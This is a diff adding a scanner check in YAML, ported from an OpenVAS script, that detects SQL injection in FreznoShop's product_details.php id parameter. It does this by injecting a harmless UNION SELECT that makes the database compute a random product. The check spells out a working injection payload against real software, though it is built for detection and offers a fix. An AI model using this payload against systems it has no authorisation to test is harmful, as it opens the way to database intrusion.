@@ -1,0 +1,116 @@
+# FreznoShop product_details.php id SQL injection (no CVE)
+#
+# product_details.php pastes the raw `id` GET value into a 12-column product SELECT and prints
+# column 3. A UNION SELECT appended to a non-matching id therefore puts attacker-chosen values
+# into the page. Probed in /freznoshop, /shop and the web root.
+#
+# Differences from the source NASL, all deliberate:
+#   - proof is a database-computed product of two random numbers
+#     (CONCAT(0x4e4f43544953,<a>*<b>,0x454e44) in the printed column), which appears
+#     nowhere in the request, instead of the fixed hex string "SQL-Injection-Test"
+#     that any page echoing the URL would show;
+#   - the common install directories are probed as well as the web root.
+#
+# Ported from OpenVAS/Greenbone NVT 2009/freznoshop_34496.nasl
+# (GPL-2.0-only).
+uid: e373a145-ec63-413b-b972-0be677d43f3b
+name: "FreznoShop product_details.php SQL Injection"
+description: |
+  Tests FreznoShop for SQL injection in the id parameter of
+  product_details.php. In /freznoshop, /shop and the web root, once product_details.php answers with HTTP 200,
+  the feed requests it with a non-matching id followed by a UNION SELECT that has
+  the database compute the product of two random numbers framed by a NOCTIS marker in
+  one of the twelve columns. The marker with the correct product in the page confirms that
+  the database ran the injected query; the product is not part of the request, so a page
+  that only echoes the URL is not reported. No table row is read and nothing is changed.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [freznoshop, php, mysql, sqli, union, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/34496"
+  # OpenVAS/Greenbone NASL 2009/freznoshop_34496.nasl (GPL-2.0-only)
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100000, 999999) }'
+    store_as: m
+
+  - id: mint-marker
+    action: script
+    code: '"NOCTIS" + (m.a * m.b) + "END"'
+    store_as: marker
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: ""
+
+  # ── Loop group: every step below runs once per candidate install dir ─────
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/freznoshop", "/shop", ""]
+      var: dir
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  # The page must exist (NASL precondition).
+  - id: exists
+    action: http_request
+    method: GET
+    path: "{{dir}}/product_details.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: gate
+    action: script
+    code: 'page.status == 200'
+    store_as: present
+
+  # id = -22 UNION SELECT 1,2,CONCAT(0x4e4f43544953,<a>*<b>,0x454e44),4,5,6,7,8,9,10,11,12-- -
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{dir}}/product_details.php?id=-22%20UNION%20SELECT%201,2,CONCAT(0x4e4f43544953,{{m.a}}*{{m.b}},0x454e44),4,5,6,7,8,9,10,11,12--%20-"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: "present == true && proof == \"\""
+    store_as: inj
+
+  - id: verdict
+    action: script
+    code: |
+      if proof != "" { proof }
+      else if present == true && type_of(inj.body) == "string" && stridx(inj.body, marker) >= 0 { marker }
+      else { "" }
+    store_as: proof
+
+  - id: report
+    action: match
+    source: proof
+    pattern: "^NOCTIS[0-9]+END$"
+    on_match:
+      finding:
+        title: "FreznoShop product_details.php SQL Injection"
+        description: "A GET request to product_details.php with a UNION SELECT appended to the id value made the database compute the product of two random numbers, which came back in the page. Any query the database user may run can be injected the same way."
+        remediation: "FreznoShop has no fixed release. Remove the application or restrict access to it, or cast the id parameter to an integer before it is used in the query."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{dir}}/product_details.php?id=-22 UNION SELECT ... CONCAT(0x4e4f43544953,{{m.a}}*{{m.b}},0x454e44) returned the database-computed marker {{proof}}"
+      stop: true
